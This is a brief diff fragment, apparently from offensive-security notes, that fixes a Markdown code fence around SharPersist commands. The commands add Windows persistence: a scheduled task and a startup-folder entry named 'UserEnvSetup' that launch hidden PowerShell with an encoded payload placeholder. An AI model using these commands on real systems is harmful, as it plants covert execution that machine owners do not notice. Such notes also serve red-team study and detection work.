@@ -18,7 +18,6 @@ SharPersist.exe -t schtask -c "C:\Windows\System32\WindowsPowerShell\v1.0\powers
 
 ```
 SharPersist.exe -t startupfolder -c "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -a "-nop -w hidden -enc <payload>" -f "UserEnvSetup" -m add
-
-
+```
 
 
